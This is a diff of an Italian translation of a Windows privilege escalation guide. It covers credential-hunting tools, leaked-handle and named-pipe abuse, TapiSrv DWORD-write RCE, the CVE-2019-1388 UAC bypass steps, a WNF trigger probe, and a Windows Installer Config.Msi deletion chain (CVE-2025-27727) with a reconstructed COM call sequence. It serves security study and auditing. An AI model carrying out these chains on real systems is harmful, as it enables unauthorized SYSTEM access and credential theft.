-[**Winpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) cerca automaticamente tutti i file contenenti le password menzionate in questa pagina.\
+[**MSF-Credentials Plugin**](https://github.com/carlospolop/MSF-Credentials) **è un plugin di msf** che ho creato per **eseguire automaticamente ogni modulo POST di Metasploit che cerca credenziali** nel sistema della vittima.\
+[**Winpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) cerca automaticamente tutti i file che contengono le password menzionate in questa pagina.\
 [**Lazagne**](https://github.com/AlessandroZ/LaZagne) è un altro ottimo strumento per estrarre password da un sistema.
 
 Lo strumento [**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) cerca **sessioni**, **nomi utente** e **password** di diversi strumenti che salvano questi dati in testo in chiaro (PuTTY, WinSCP, FileZilla, SuperPuTTY e RDP)
@@ -2140,29 +2142,29 @@ Invoke-SessionGopher -AllDomain -o
 Invoke-SessionGopher -AllDomain -u domain.com\adm-arvanaghi -p s3cr3tP@ss
 ```
 
-## Handle trapelati
+## <span class="translation-source-anchor" id="leaked-handlers"></span>Gestori trapelati
 
-Immagina che **un processo in esecuzione come SYSTEM apra un nuovo processo** (`OpenProcess()`) con **accesso completo**. Lo stesso processo **crea anche un nuovo processo** (`CreateProcess()`) **con privilegi bassi, ma che eredita tutti gli handle aperti del processo principale**.\
-Quindi, se hai **accesso completo al processo con privilegi bassi**, puoi recuperare l’**handle aperto sul processo privilegiato** creato con `OpenProcess()` e **iniettare una shellcode**.\
-[Leggi questo esempio per maggiori informazioni su **come rilevare e sfruttare questa vulnerabilità**.](leaked-handle-exploitation.md)\
-[Leggi questo [**altro post per una spiegazione più completa su come verificare e abusare di altri handle aperti di processi e thread ereditati con diversi livelli di autorizzazione (non solo accesso completo)**](http://dronesec.pw/blog/2019/08/22/exploiting-leaked-process-and-thread-handles/).
+Immagina che **un processo in esecuzione come SYSTEM apra un nuovo processo** (`OpenProcess()`) con **accesso completo**. Lo stesso processo **crea anche un nuovo processo** (`CreateProcess()`) **con privilegi ridotti, ma ereditando tutti gli handle aperti del processo principale**.\
+Quindi, se hai **accesso completo al processo con privilegi ridotti**, puoi acquisire l'**handle aperto al processo privilegiato creato** con `OpenProcess()` e **iniettare uno shellcode**.\
+[Leggi questo esempio per saperne di più su **come rilevare e sfruttare questa vulnerabilità**.](leaked-handle-exploitation.md)\
+[Leggi **quest'altro articolo per una spiegazione più completa su come testare e abusare di altri handle aperti di processi e thread ereditati con diversi livelli di autorizzazione (non solo accesso completo)**](http://dronesec.pw/blog/2019/08/22/exploiting-leaked-process-and-thread-handles/).
 
-## Named Pipe Client Impersonation
+## <span class="translation-source-anchor" id="named-pipe-client-impersonation"></span>Falsificazione dell'identità di un client Named Pipe
 
-I segmenti di memoria condivisa, chiamati **pipe**, consentono la comunicazione tra processi e il trasferimento di dati.
+I segmenti di memoria condivisa, detti **pipe**, consentono la comunicazione tra processi e il trasferimento dei dati.
 
-Windows offre una funzionalità chiamata **Named Pipes**, che consente a processi non correlati di condividere dati, anche attraverso reti diverse. È simile a un’architettura client/server, con ruoli definiti come **named pipe server** e **named pipe client**.
+Windows offre una funzionalità chiamata **Named Pipe**, che consente a processi non correlati di condividere dati, anche attraverso reti diverse. È simile a un'architettura client/server, con ruoli definiti come **server della named pipe** e **client della named pipe**.
 
-Quando un **client** invia dati tramite una pipe, il **server** che l’ha configurata può **assumere l’identità** del **client**, a condizione che disponga dei diritti **SeImpersonate** necessari. Individuare un **processo privilegiato** che comunica tramite una pipe che puoi imitare offre l’opportunità di **ottenere privilegi più elevati**, assumendo l’identità di quel processo quando interagisce con la pipe che hai creato. Per istruzioni su come eseguire questo attacco, consulta le guide disponibili [**qui**](named-pipe-client-impersonation.md) e [**qui**](#from-high-integrity-to-system).
+Quando un **client** invia dati attraverso una pipe, il **server** che ha configurato la pipe può **assumere l'identità** del **client**, a condizione che disponga dei diritti **SeImpersonate** necessari. Individuare un **processo privilegiato** che comunica tramite una pipe che puoi imitare offre l'opportunità di **ottenere privilegi più elevati** , assumendo l'identità di quel processo quando interagisce con la pipe che hai creato. Per istruzioni su come eseguire un attacco di questo tipo, puoi consultare le guide [**qui**](named-pipe-client-impersonation.md) e [**qui**](#from-high-integrity-to-system).
 
-Inoltre, il seguente strumento consente di **intercettare la comunicazione di una named pipe con uno strumento come Burp:** [**https://github.com/gabriel-sztejnworcel/pipe-intercept**](https://github.com/gabriel-sztejnworcel/pipe-intercept) **e questo strumento permette di elencare e visualizzare tutte le pipe per individuare privesc** [**https://github.com/cyberark/PipeViewer**](https://github.com/cyberark/PipeViewer)
+Inoltre, il seguente strumento consente di **intercettare la comunicazione di una named pipe con uno strumento come Burp:** [**https://github.com/gabriel-sztejnworcel/pipe-intercept**](https://github.com/gabriel-sztejnworcel/pipe-intercept) **e questo strumento consente di elencare e visualizzare tutte le pipe per individuare le escalation di privilegi** [**https://github.com/cyberark/PipeViewer**](https://github.com/cyberark/PipeViewer)
 
-## Telephony tapsrv remote DWORD write to RCE
+## <span class="translation-source-anchor" id="telephony-tapsrv-remote-dword-write-to-rce"></span>Scrittura remota di un DWORD tramite tapsrv per ottenere RCE
 
-Il servizio Telephony (TapiSrv) in modalità server espone `\\pipe\\tapsrv` (MS-TRP). Un client remoto autenticato può abusare del percorso degli eventi asincroni basato su mailslot per trasformare `ClientAttach` in una **scrittura arbitraria di 4 byte** in qualsiasi file esistente scrivibile da `NETWORK SERVICE`, quindi ottenere i diritti di amministratore di Telephony e caricare una DLL arbitraria come servizio. Flusso completo:
+Il servizio Telephony (TapiSrv) in modalità server espone `\\pipe\\tapsrv` (MS-TRP). Un client remoto autenticato può abusare del percorso degli eventi asincroni basato su mailslot per trasformare `ClientAttach` in una **scrittura di 4 byte** arbitraria su qualsiasi file esistente scrivibile da `NETWORK SERVICE`, quindi ottenere i diritti di amministratore di Telephony e caricare una DLL arbitraria come servizio. Flusso completo:
 
 - `ClientAttach` con `pszDomainUser` impostato su un percorso esistente scrivibile → il servizio lo apre tramite `CreateFileW(..., OPEN_EXISTING)` e lo usa per le scritture degli eventi asincroni.
-- Ogni evento scrive in quell’handle il valore controllato dall’attaccante di `InitContext`, impostato da `Initialize`. Registra un’app line con `LRegisterRequestRecipient` (`Req_Func 61`), attiva `TRequestMakeCall` (`Req_Func 121`), recupera l’evento tramite `GetAsyncEvents` (`Req_Func 0`), quindi annulla la registrazione/arresta il servizio per ripetere le scritture in modo deterministico.
+- Ogni evento scrive in quell'handle il valore `InitContext`, controllato dall'autore dell'attacco, proveniente da `Initialize`. Registra un'applicazione di linea con `LRegisterRequestRecipient` (`Req_Func 61`), attiva `TRequestMakeCall` (`Req_Func 121`), recupera i dati tramite `GetAsyncEvents` (`Req_Func 0`), quindi annulla la registrazione e arresta il servizio per ripetere le scritture in modo deterministico.
 - Aggiungiti a `[TapiAdministrators]` in `C:\Windows\TAPI\tsec.ini`, riconnettiti, quindi chiama `GetUIDllName` con il percorso di una DLL arbitraria per eseguire `TSPI_providerUIIdentify` come `NETWORK SERVICE`.
 
 Maggiori dettagli:
@@ -2171,23 +2173,23 @@ Maggiori dettagli:
 telephony-tapsrv-arbitrary-dword-write-to-rce.md
 {{#endref}}
 
-## Varie
+## <span class="translation-source-anchor" id="misc"></span>Varie
 
-### Estensioni di file che possono eseguire contenuti in Windows
+### <span class="translation-source-anchor" id="file-extensions-that-could-execute-stuff-in-windows"></span>Estensioni di file che possono eseguire codice in Windows
 
 Consulta la pagina **[https://filesec.io/](https://filesec.io/)**
 
-### Abuso dei gestori di protocollo / ShellExecute tramite renderer Markdown
+### <span class="translation-source-anchor" id="protocol-handler--shellexecute-abuse-via-markdown-renderers"></span>Abuso di gestori di protocollo e ShellExecute tramite renderer Markdown
 
-I link Markdown cliccabili passati a `ShellExecuteExW` possono attivare gestori URI pericolosi (`file:`, `ms-appinstaller:` o qualsiasi schema registrato) ed eseguire file controllati dall’attaccante con i privilegi dell’utente corrente. Vedi:
+I link Markdown cliccabili inoltrati a `ShellExecuteExW` possono attivare gestori URI pericolosi (`file:`, `ms-appinstaller:` o qualsiasi schema registrato) ed eseguire file controllati da un aggressore come utente corrente. Vedi:
 
 {{#ref}}
 ../protocol-handler-shell-execute-abuse.md
 {{#endref}}
 
-### **Monitoraggio delle righe di comando per individuare password**
+### <span class="translation-source-anchor" id="monitoring-command-lines-for-passwords"></span>**Monitorare le righe di comando alla ricerca di password**
 
-Quando ottieni una shell come utente, potrebbero esserci attività pianificate o altri processi in esecuzione che **passano credenziali nella riga di comando**. Lo script seguente acquisisce le righe di comando dei processi ogni due secondi e confronta lo stato corrente con quello precedente, mostrando eventuali differenze.
+Quando si ottiene una shell come utente, potrebbero esserci attività pianificate o altri processi in esecuzione che **passano credenziali nella riga di comando**. Lo script qui sotto acquisisce le righe di comando dei processi ogni due secondi e confronta lo stato corrente con quello precedente, mostrando eventuali differenze.
 
 ```bash
 while($true)
@@ -2199,13 +2201,13 @@ while($true)
 }
 ```
 
-## Rubare password dai processi
+## <span class="translation-source-anchor" id="stealing-passwords-from-processes"></span>Rubare password dai processi
 
-## Da un utente con privilegi bassi a NT\AUTHORITY SYSTEM (CVE-2019-1388) / UAC Bypass
+## <span class="translation-source-anchor" id="from-low-priv-user-to-ntauthority-system-cve-2019-1388--uac-bypass"></span>Da utente con privilegi bassi a NT\AUTHORITY SYSTEM (CVE-2019-1388) / bypass UAC
 
-Se hai accesso all’interfaccia grafica (tramite console o RDP) e UAC è abilitato, in alcune versioni di Microsoft Windows è possibile eseguire un terminale o qualsiasi altro processo come "NT\AUTHORITY SYSTEM" partendo da un utente senza privilegi.
+Se si ha accesso all'interfaccia grafica (tramite console o RDP) e UAC è abilitato, in alcune versioni di Microsoft Windows è possibile eseguire un terminale o qualsiasi altro processo, ad esempio "NT\AUTHORITY SYSTEM", da un utente senza privilegi.
 
-Questo permette di aumentare i privilegi e aggirare UAC contemporaneamente, sfruttando la stessa vulnerabilità. Inoltre, non è necessario installare nulla e il binario utilizzato durante il processo è firmato e rilasciato da Microsoft.
+Ciò consente di aumentare i privilegi e aggirare UAC contemporaneamente, sfruttando la stessa vulnerabilità. Inoltre, non è necessario installare nulla e il binario usato durante il processo è firmato e distribuito da Microsoft.
 
 Alcuni dei sistemi interessati sono i seguenti:
 
@@ -2231,7 +2233,7 @@ Windows 10 1703	15063	link NOT opened
 Windows 10 1709	16299	link NOT opened
 ```
 
-Per sfruttare questa vulnerabilità, è necessario eseguire i seguenti passaggi:
+Per sfruttare questa vulnerabilità, è necessario seguire questi passaggi:
 
 ```
 1) Right click on the HHUPD.EXE file and run it as Administrator.
@@ -2251,44 +2253,44 @@ Per sfruttare questa vulnerabilità, è necessario eseguire i seguenti passaggi:
 8) Remember to cancel setup and the UAC prompt to return to your desktop.
 ```
 
-Hai a disposizione tutti i file e le informazioni necessari nel seguente repository GitHub:
+Tutti i file e le informazioni necessari sono disponibili nel seguente repository GitHub:
 
 https://github.com/jas502n/CVE-2019-1388<sup>[[35]](#references)</sup>
 
-## Da Medium a High Integrity Level / bypass UAC
+## <span class="translation-source-anchor" id="from-administrator-medium-to-high-integrity-level--uac-bypass"></span>Da Amministratore con livello di integrità medio a livello di integrità alto / bypass UAC
 
-Leggi questo per **imparare i livelli di integrità**:
+Leggi questo per **scoprire i livelli di integrità**:
 
 
 {{#ref}}
 integrity-levels.md
 {{#endref}}
 
-Poi **leggi questo per imparare cos'è UAC e i bypass UAC:**
+Quindi **leggi questo per scoprire UAC e i bypass di UAC:**
 
 
 {{#ref}}
 ../authentication-credentials-uac-and-efs/uac-user-account-control.md
 {{#endref}}
 
-## Junction delle directory di upload in una directory servita
+## <span class="translation-source-anchor" id="upload-directory-junctions-into-a-served-root"></span>Caricare junction di directory in una directory radice servita
 
-Un'applicazione può creare una sottodirectory di upload prevedibile, scrivervi un nome file fornito dall'utente e poi elaborare il file. Se un utente con privilegi ridotti può rimuovere e sostituire quella sottodirectory con una junction NTFS prima della scrittura lato server, la scrittura potrebbe seguire la junction fino a una directory servita dal web server. Uno script inserito lì può essere eseguito con l'identità del servizio web, se il server esegue quel tipo di file. Si tratta di una possibilità di scrittura arbitraria specifica dell'applicazione; una directory di upload scrivibile o una junction esistente, da sole, non lo dimostrano.
+Un'applicazione può creare una sottodirectory di caricamento con un nome prevedibile, scrivervi un nome file fornito dal chiamante e quindi elaborare il file. Se un utente con privilegi bassi può rimuovere e sostituire tale sottodirectory con una junction NTFS prima della scrittura lato server, la scrittura potrebbe seguire la junction e raggiungere una directory pubblicata sul web. Uno script inserito in quella posizione può essere eseguito con l'identità del servizio web, se il server esegue quel tipo di file. Si tratta di una possibilità di scrittura arbitraria specifica dell'applicazione; una directory di caricamento scrivibile o una junction già esistente, da sole, non la dimostrano.
 
-Controlla la costruzione esatta del percorso e la tempistica nel gestore di upload, i diritti effettivi dell'utente per eliminare e creare la sottodirectory, le ACL effettive della destinazione, se il processo di scrittura segue i reparse point e se il web server esegue i file in quella destinazione. Verifica separatamente le identità dei processi di scrittura e del web server. Un inventario passivo può mostrare le ACL delle directory e i metadati dei reparse point, ma non può stabilire il comportamento del gestore né un'eventuale sostituzione futura con una junction. Se l'esecuzione avviene con un account di servizio, controlla il **token effettivo del processo** prima di considerare un eventuale percorso separato basato sui privilegi del token.
+Verifica l'esatta costruzione del percorso e la tempistica nel gestore di caricamento, i diritti effettivi dell'utente per eliminare e creare la sottodirectory, gli ACL effettivi della destinazione, se il processo di scrittura segue i punti di analisi e se il server web esegue i file in quella destinazione. Verifica separatamente le identità dei processi di scrittura e del server web. Un inventario passivo può mostrare gli ACL delle directory e i metadati dei punti di analisi, ma non può stabilire il comportamento del gestore né un'eventuale sostituzione futura con una junction. Se l'esecuzione avviene con un account di servizio, esamina il **token effettivo del processo** prima di prendere in considerazione un percorso distinto basato sui privilegi del token.
 
-## Pulizia di attività pianificate privilegiate attivata da WNF
+## <span class="translation-source-anchor" id="wnf-triggered-privileged-scheduled-task-cleanup"></span>Pulizia di attività pianificate con privilegi elevati attivata da WNF
 
-Un'attività pianificata che rifiuta l'esecuzione manuale può comunque esporre un trigger utilizzabile da un utente non privilegiato. Quando esegui l'audit di un'attività privilegiata, esportane l'XML e controlla **tutti** i trigger, oltre alla DACL dell'attività, al principal e all'azione. In particolare, un `WnfStateChangeTrigger` indica uno stato di Windows Notification Facility (WNF); se quello stato securizzabile consente all'utente corrente di pubblicare un aggiornamento, l'utente può avviare indirettamente l'attività con l'identità configurata, nonostante `<AllowStartOnDemand>false</AllowStartOnDemand>`.<sup>[[43]](#references)</sup>
+Un'attività pianificata che impedisce l'esecuzione manuale può comunque esporre un trigger accessibile senza privilegi. Quando si verifica un'attività con privilegi elevati, esportane l'XML ed esamina **tutti** i trigger, oltre alla DACL, al principal e all'azione dell'attività. In particolare, un `WnfStateChangeTrigger` identifica uno stato di Windows Notification Facility (WNF); se tale stato securizzabile consente all'utente corrente di pubblicare un aggiornamento, l'utente può avviare indirettamente l'attività con l'identità configurata, nonostante `<AllowStartOnDemand>false</AllowStartOnDemand>`.<sup>[[43]](#references)</sup>
 
-Per esempio, l'attività Recall `\Microsoft\Windows\WindowsAI\Recall\PolicyConfiguration` veniva eseguita come SYSTEM, accettava aggiornamenti allo stato WNF `7508BCA32C079E41` da un utente standard e poi controllava `%LOCALAPPDATA%\CoreAIPlatform.00\UKP\{GUID}`, anche quando Recall era disabilitato.<sup>[[43]](#references)</sup>
+Ad esempio, l'attività Recall `\Microsoft\Windows\WindowsAI\Recall\PolicyConfiguration` veniva eseguita come SYSTEM, accettava da un utente standard aggiornamenti allo stato WNF `7508BCA32C079E41` e quindi esaminava `%LOCALAPPDATA%\CoreAIPlatform.00\UKP\{GUID}` anche quando Recall era disabilitato.<sup>[[43]](#references)</sup>
 
 ```powershell
 schtasks /query /tn "<TASK>" /xml > task.xml
 Select-String -Path .\task.xml -Pattern 'WnfStateChangeTrigger|StateName|UserId|ClassId|AllowStartOnDemand'
 ```
 
-Per verificare la raggiungibilità, risolvi `ZwUpdateWnfStateData` da `ntdll.dll`, invia un aggiornamento vuoto per il nome di stato di otto byte e confronta lo stato restituito con i dati dell’ultima esecuzione dell’attività o con l’attività registrata da Procmon. La probe ridotta seguente usa la sequenza di byte dell’esempio dell’attività Recall; sostituisci i byte con quelli esportati per l’attività da verificare.<sup>[[43]](#references)</sup>
+Per verificare la raggiungibilità, risolvi `ZwUpdateWnfStateData` da `ntdll.dll`, invia un aggiornamento vuoto per il nome dello stato di otto byte e confronta lo stato restituito con i dati dell'ultima esecuzione dell'attività o con l'attività di Procmon. La sonda ridotta seguente usa la sequenza di byte dell'esempio dell'attività Recall; sostituisci i byte con quelli esportati per l'attività da testare.<sup>[[43]](#references)</sup>
 
 ```c
 #include <windows.h>
@@ -2303,31 +2305,31 @@ int main(void) {
 }
 ```
 
-### Trasformare il cleanup ricorsivo in una cancellazione privilegiata
+### <span class="translation-source-anchor" id="turning-recursive-cleanup-into-privileged-deletion"></span>Trasformare la pulizia ricorsiva in un'eliminazione con privilegi elevati
 
-La primitiva utile non è il solo trigger, ma una routine di cleanup privilegiata che accetta una directory controllata dall’attaccante. Segui l’operazione dall’enumerazione alla modifica finale: l’individuazione di profili/sessioni, i figli selezionati tramite wildcard, `SHCreateItemFromParsingName` e `IFileOperation::DeleteItem` sono forti indicatori del fatto che un percorso verificato in precedenza verrà poi attraversato ricorsivamente. Se i discendenti non vengono aperti relativamente a handle di directory fidati e convalidati prima della cancellazione, l’attaccante può modificare la risoluzione del percorso tra enumerazione e utilizzo.<sup>[[43]](#references)</sup>
+L'elemento utile non è il solo trigger, ma una routine di pulizia con privilegi elevati che accetta una directory controllata dall'utente malintenzionato. Traccia l'operazione dall'enumerazione alla modifica finale: individuazione di profili/sessioni, elementi figlio selezionati tramite caratteri jolly, `SHCreateItemFromParsingName` e `IFileOperation::DeleteItem` sono forti indizi che un percorso già verificato verrà poi attraversato ricorsivamente. Se gli elementi discendenti non vengono aperti in relazione a handle di directory attendibili e convalidati prima dell'eliminazione, un utente malintenzionato può modificare la risoluzione del percorso tra l'enumerazione e l'utilizzo.<sup>[[43]](#references)</sup>
 
-Combina il trigger WNF con la [sostituzione tramite oplock, junction e symlink dell’Object Manager](#from-folder-contents-delete-to-system-eop) descritta sotto: l’oplock sospende il cleaner dopo che ha selezionato il figlio legittimo, mentre l’antenato scrivibile viene sostituito, così che la cancellazione privilegiata ripresa risolva il percorso tramite `\RPC Control` fino alla destinazione protetta. Nella chain di Recall, questo ha permesso la cancellazione come SYSTEM di `C:\Config.Msi`, necessaria per la tecnica di rollback MSI documentata.<sup>[[31]](#references)[[43]](#references)</sup>
+Abbina il trigger WNF alla [sostituzione tramite oplock, junction e collegamento simbolico di Object Manager](#from-folder-contents-delete-to-system-eop) descritta di seguito: l'oplock sospende il processo di pulizia dopo che ha selezionato l'elemento figlio legittimo, mentre l'elemento antenato scrivibile viene sostituito, in modo che l'eliminazione con privilegi elevati, una volta ripresa, risolva il percorso tramite `\RPC Control` fino alla destinazione protetta. Nella catena Recall, ciò ha prodotto l'eliminazione da parte di SYSTEM di `C:\Config.Msi` richiesta dalla tecnica documentata di rollback MSI.<sup>[[31]](#references)[[43]](#references)</sup>
 
-### I discendenti annidati aggirano le correzioni superficiali ai reparse point
+### <span class="translation-source-anchor" id="nested-descendants-bypass-shallow-reparse-point-fixes"></span>Gli elementi discendenti annidati aggirano le correzioni superficiali dei punti di analisi
 
-Convalidare solo la root controllata dall’attaccante e il suo figlio immediato non protegge una cancellazione ricorsiva basata sul percorso. Mantieni legittimi quegli oggetti verificati e sposta la sostituzione tramite junction/oplock in un figlio ulteriore: `IFileOperation::DeleteItem` raggiungerà infine il discendente non convalidato e seguirà la sua nuova destinazione. CVE-2026-20941 è stata causata proprio da questo tipo di correzione incompleta: la prima patch di Recall convalidava `UKP` e la directory con nome simile a un GUID, ma manteneva la vecchia operazione di cancellazione ricorsiva.<sup>[[43]](#references)</sup>
+Convalidare solo la radice controllata dall'utente malintenzionato e il suo elemento figlio immediato non protegge da un'eliminazione ricorsiva basata sul percorso. Lascia legittimi gli oggetti verificati e sposta la sostituzione tramite junction/oplock in un ulteriore elemento figlio al loro interno; `IFileOperation::DeleteItem` raggiungerà infine l'elemento discendente non convalidato e seguirà la nuova destinazione. CVE-2026-20941 è stata causata proprio da questa categoria di correzione incompleta: la prima patch di Recall convalidava `UKP` e la directory con nome nel formato GUID, ma manteneva la precedente operazione di eliminazione ricorsiva.<sup>[[43]](#references)</sup>
 
-Il pattern sicuro consiste nell’aprire **ogni discendente** relativamente a un handle di directory già fidato, ottenere e verificare il percorso/oggetto finale risolto e applicare la disposizione di cancellazione a quell’handle verificato. Non convalidare un prefisso per poi tornare a una cancellazione ricorsiva basata sul percorso. Durante la revisione della patch, esamina anche le strutture nel punto effettivo della chiamata: in questo caso, l’ispezione runtime di `OBJECT_ATTRIBUTES` in `NtCreateFile` ha mostrato un `RootDirectory` non nullo e un nome relativo `{GUID}\\secure_file.lock`, smentendo l’output fuorviante del decompilatore che suggeriva una seconda primitiva `FILE_DELETE_ON_CLOSE`.<sup>[[43]](#references)</sup>
+La procedura sicura consiste nell'aprire **ogni elemento discendente** in relazione a un handle di directory già attendibile, ottenere e verificare il percorso/oggetto finale risolto e applicare la disposizione di eliminazione a tale handle verificato. Non convalidare un prefisso per poi tornare a un'eliminazione ricorsiva basata sul percorso. Durante la revisione della patch, esamina anche le strutture nel punto effettivo della chiamata: in questo caso, l'ispezione in fase di esecuzione di `OBJECT_ATTRIBUTES` in `NtCreateFile` ha mostrato un `RootDirectory` non nullo e un nome relativo `{GUID}\\secure_file.lock`, smentendo l'output fuorviante del decompilatore che suggeriva una seconda primitiva `FILE_DELETE_ON_CLOSE`.<sup>[[43]](#references)</sup>
 
-## Da cancellazione/spostamento/rinomina arbitraria di cartelle a EoP come SYSTEM
+## <span class="translation-source-anchor" id="from-arbitrary-folder-deletemoverename-to-system-eop"></span>Dall'eliminazione/spostamento/rinomina di cartelle arbitrarie all'elevazione di privilegi a SYSTEM
 
-La tecnica è descritta [**in questo post del blog**](https://www.zerodayinitiative.com/blog/2022/3/16/abusing-arbitrary-file-deletes-to-escalate-privilege-and-other-great-tricks) e il codice exploit è [**disponibile qui**](https://github.com/thezdi/PoC/tree/main/FilesystemEoPs).<sup>[[31]](#references)[[32]](#references)</sup>
+La tecnica descritta [**in questo post del blog**](https://www.zerodayinitiative.com/blog/2022/3/16/abusing-arbitrary-file-deletes-to-escalate-privilege-and-other-great-tricks) con codice di exploit [**disponibile qui**](https://github.com/thezdi/PoC/tree/main/FilesystemEoPs).<sup>[[31]](#references)[[32]](#references)</sup>
 
-L’attacco consiste essenzialmente nell’abusare della funzionalità di rollback di Windows Installer per sostituire file legittimi con file malevoli durante il processo di disinstallazione. A tal fine, l’attaccante deve creare un **installer MSI malevolo** da usare per dirottare la cartella `C:\Config.Msi`, che Windows Installer userà in seguito per archiviare i file di rollback durante la disinstallazione di altri pacchetti MSI. I file di rollback verranno modificati in modo da contenere il payload malevolo.
+L’attacco consiste essenzialmente nello sfruttare la funzionalità di rollback di Windows Installer per sostituire file legittimi con file dannosi durante il processo di disinstallazione. A questo scopo, l’attaccante deve creare un **programma di installazione MSI dannoso** , che verrà usato per dirottare la cartella `C:\Config.Msi`, che verrà poi usata da Windows Installer per archiviare i file di rollback durante la disinstallazione di altri pacchetti MSI; i file di rollback saranno stati modificati in modo da contenere il payload dannoso.
 
-### Iniezione del percorso di cleanup COM di Windows Installer (CVE-2025-27727)
+### <span class="translation-source-anchor" id="windows-installer-com-cleanup-path-injection-cve-2025-27727"></span>Iniezione del percorso di pulizia COM di Windows Installer (CVE-2025-27727)
 
-Un client con privilegi ridotti può raggiungere il servizio `msiexec.exe` eseguito come SYSTEM tramite l’oggetto COM `CMsiConfigurationManager` (CLSID/IID `{000C101C-0000-0000-C000-000000000046}`). Il reverse engineering ha individuato le chiamate `IMsiServer` rilevanti: `MsiBeginTransactionW` all’offset `0xA0` della vtable, `SetEEUIDirectoryAndFilter` a `0xC8` e `CleanupTempPackages` a `0x50`. Questi nomi e offset sono stati ricavati tramite reverse engineering e possono variare tra build.<sup>[[41]](#references)</sup>
+Un client con privilegi limitati può raggiungere il servizio `msiexec.exe` in esecuzione come SYSTEM tramite l’oggetto COM `CMsiConfigurationManager` (CLSID/IID `{000C101C-0000-0000-C000-000000000046}`). Il reverse engineering ha identificato le chiamate `IMsiServer` pertinenti: `MsiBeginTransactionW` all’offset vtable `0xA0`, `SetEEUIDirectoryAndFilter` all’offset `0xC8` e `CleanupTempPackages` all’offset `0x50`. Questi nomi e offset sono stati ricavati tramite reverse engineering e possono variare tra le diverse build.<sup>[[41]](#references)</sup>
 
-Per un utente non amministratore, `SetEEUIDirectoryAndFilter` impersona il chiamante solo mentre apre il percorso fornito con `DELETE`, `FILE_FLAG_BACKUP_SEMANTICS` e `FILE_FLAG_OPEN_REPARSE_POINT`. Ciò dimostra che il chiamante può cancellare la directory ed evita di seguire un reparse point, ma **non** collega l’oggetto file verificato al cleanup successivo né dimostra che sia stato creato da Windows Installer.<sup>[[41]](#references)</sup>
+Per un utente non amministratore, `SetEEUIDirectoryAndFilter` impersona il chiamante solo durante l’apertura del percorso fornito con `DELETE`, `FILE_FLAG_BACKUP_SEMANTICS` e `FILE_FLAG_OPEN_REPARSE_POINT`. Ciò dimostra che il chiamante può eliminare la directory ed evita di seguire un punto di analisi, ma **non** associa l’oggetto file verificato alla successiva operazione di pulizia né dimostra che sia stato creato da Windows Installer.<sup>[[41]](#references)</sup>
 
-Dopo `MsiBeginTransactionW`, `SetEEUIDirectoryAndFilter` pianifica il percorso come cartella, indipendentemente dall’argomento di filtro fornito dal chiamante. Il servizio scrive un valore `REG_DWORD` con nome specifico in `HKLM\Software\Microsoft\Windows\CurrentVersion\Installer\TempPackages`: il nome del valore è il percorso controllato dal chiamante e il dato `0x00000002` è il flag della cartella. `CleanupTempPackages(NULL, FALSE)` avvia quindi direttamente il cleanup. Il worker con privilegi elevati enumera i valori del registro e passa le voci delle cartelle a `FDeleteFolder` ricorsivo senza verificarne la provenienza. Se la rimozione normale fallisce, il codice chiama anche `LockdownPath`, azzera gli attributi dei file e riprova.<sup>[[41]](#references)</sup>
+Dopo `MsiBeginTransactionW`, `SetEEUIDirectoryAndFilter` pianifica il percorso come cartella, indipendentemente dall’argomento di filtro fornito dal chiamante. Il servizio scrive un valore `REG_DWORD` denominato sotto `HKLM\Software\Microsoft\Windows\CurrentVersion\Installer\TempPackages`: il nome del valore è il percorso controllato dal chiamante e il dato `0x00000002` indica il flag di cartella. `CleanupTempPackages(NULL, FALSE)` avvia quindi direttamente la pulizia. Il worker con privilegi elevati enumera i valori del registro e passa le voci di tipo cartella a `FDeleteFolder` ricorsivo, senza verificare la provenienza del percorso. Se la rimozione normale non riesce, il codice chiama anche `LockdownPath`, cancella gli attributi del file e riprova.<sup>[[41]](#references)</sup>
 
 La sequenza minima di chiamate ricostruita da `msi.dll` è:<sup>[[41]](#references)</sup>
 
@@ -2343,121 +2345,121 @@ server->SetEEUIDirectoryAndFilter(L"C:\\Config.Msi", 0);
 server->CleanupTempPackages(NULL, FALSE);
 ```
 
-La primitiva utile consiste nel riutilizzare il percorso, non nel reindirizzare una junction. Registra una `C:\Config.Msi` creata dall’attaccante, rimuovila e lascia che Windows Installer ricrei in seguito lo stesso percorso con i dati di rollback protetti. La pulizia si fida del nome `TempPackages` obsoleto ed elimina la nuova directory come SYSTEM. Questo aggira il confine previsto da `FILE_FLAG_OPEN_REPARSE_POINT` e dalla mitigazione basata sulla fiducia nei reindirizzamenti, perché non è necessario alcun reparse point.<sup>[[41]](#references)</sup>
+La primitiva utile consiste nel riutilizzo del percorso, non nel reindirizzamento tramite junction. Registra una cartella `C:\Config.Msi` creata dall’attaccante, rimuovila e lascia che Windows Installer ricrei successivamente lo stesso percorso con dati di rollback protetti. La pulizia si fida del nome obsoleto `TempPackages` ed elimina la nuova directory come SYSTEM. Questo aggira la protezione prevista da `FILE_FLAG_OPEN_REPARSE_POINT` e la mitigazione basata sulla fiducia nei reindirizzamenti, perché non è necessario alcun punto di analisi.<sup>[[41]](#references)</sup>
 
-Questa primitiva di eliminazione si integra nella catena di rollback riportata di seguito: conserva il record separato `Installer\Folders`, elimina la `C:\Config.Msi` protetta, ricreala con una NULL DACL e mantieni un handle con autorizzazione `WRITE_DAC` aperto prima che l’installer renda più restrittiva la DACL. L’handle aperto in precedenza può ripristinare una DACL permissiva con `NtSetSecurityObject`, dopodiché il file `.rbs` generato può essere sostituito prima che il rollback riprenda.<sup>[[41]](#references)</sup>
+Questa primitiva di eliminazione si inserisce nella catena di rollback descritta di seguito: conserva il record separato `Installer\Folders`, elimina la directory protetta `C:\Config.Msi`, ricreala con una DACL NULL e mantieni un handle con autorizzazione `WRITE_DAC` prima che il programma di installazione rafforzi la DACL. L’handle aperto in precedenza può ripristinare una DACL permissiva con `NtSetSecurityObject`, dopodiché il file `.rbs` generato può essere sostituito prima che il rollback riprenda.<sup>[[41]](#references)</sup>
 
-Microsoft ha corretto il percorso impedendo a `CMsiTransaction::SetEEUIDirectoryAndFilter` di chiamare `ScheduleFileOrFolderDelete` quando è abilitato il nuovo feature gate. La chiamata COM può comunque restituire esito positivo, ma non inserisce più il percorso controllato dall’attaccante in `TempPackages`. Applica gli aggiornamenti di sicurezza Windows di aprile 2025, anziché usare il ritorno positivo del metodo come verifica della patch.<sup>[[41]](#references)[[42]](#references)</sup>
